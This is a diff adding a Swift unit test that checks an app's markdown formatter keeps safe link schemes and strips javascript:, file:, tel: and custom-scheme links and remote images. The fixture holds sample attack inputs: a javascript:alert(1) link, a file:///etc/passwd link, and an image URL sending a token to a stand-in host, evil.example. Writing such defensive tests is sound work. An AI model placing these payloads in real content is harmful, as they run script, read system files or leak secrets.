@@ -159,6 +159,29 @@ struct KorgiAppTests {
         #expect(highlighted.runs.count > 4)
     }
 
+    @Test("MarkdownInlineFormatter allowlists safe link schemes and strips remote markdown image URLs")
+    @MainActor
+    func markdownInlineFormatterLinkSchemesAndImages() {
+        let markdown = """
+        [HTTPS](https://korgi.si/docs) [HTTP](http://localhost:8080/api) [Mail](mailto:hi@korgi.si) \
+        [JS](javascript:alert(1)) [File](file:///etc/passwd) [Tel](tel:+15551234567) [Custom](korgi://chat/1) \
+        ![Tracking Pixel](https://evil.example/leak?token=secret)
+        """
+        let attributed = MarkdownInlineFormatter.parse(markdown)
+
+        let links = attributed.runs.compactMap { $0.link?.absoluteString }
+        #expect(links.contains("https://korgi.si/docs"))
+        #expect(links.contains("http://localhost:8080/api"))
+        #expect(links.contains("mailto:hi@korgi.si"))
+        #expect(!links.contains(where: { $0.lowercased().hasPrefix("javascript:") }))
+        #expect(!links.contains(where: { $0.lowercased().hasPrefix("file:") }))
+        #expect(!links.contains(where: { $0.lowercased().hasPrefix("tel:") }))
+        #expect(!links.contains(where: { $0.lowercased().hasPrefix("korgi:") }))
+
+        let imageURLs = attributed.runs.compactMap(\.imageURL)
+        #expect(imageURLs.isEmpty)
+    }
+
     @Test("KorgiLocalization switches NSLocalizedString live between English and Russian")
     @MainActor
     func liveLocalizationSwitching() {
